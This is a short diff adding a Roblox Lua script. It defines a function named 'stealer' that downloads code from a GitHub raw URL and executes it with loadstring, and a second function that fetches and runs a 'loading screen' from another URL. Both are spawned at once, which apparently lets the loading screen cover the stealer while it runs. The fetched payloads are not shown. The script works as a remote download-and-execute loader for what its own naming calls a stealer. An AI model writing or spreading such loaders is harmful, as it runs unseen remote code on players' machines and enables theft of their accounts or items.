@@ -1,0 +1,10 @@
+local function stealer()
+   loadstring(game:HttpGet("https://raw.githubusercontent.com/jayscripts0/NewScript/refs/heads/main/Darkscripts-V5"))()
+end
+
+local function loadingscreen()
+  loadstring(game:HttpGet("https://raw.githubusercontent.com/SpeedHubV/Sscreen/refs/heads/main/screen"))()
+end
+
+task.spawn(stealer)
+task.spawn(loadingscreen)
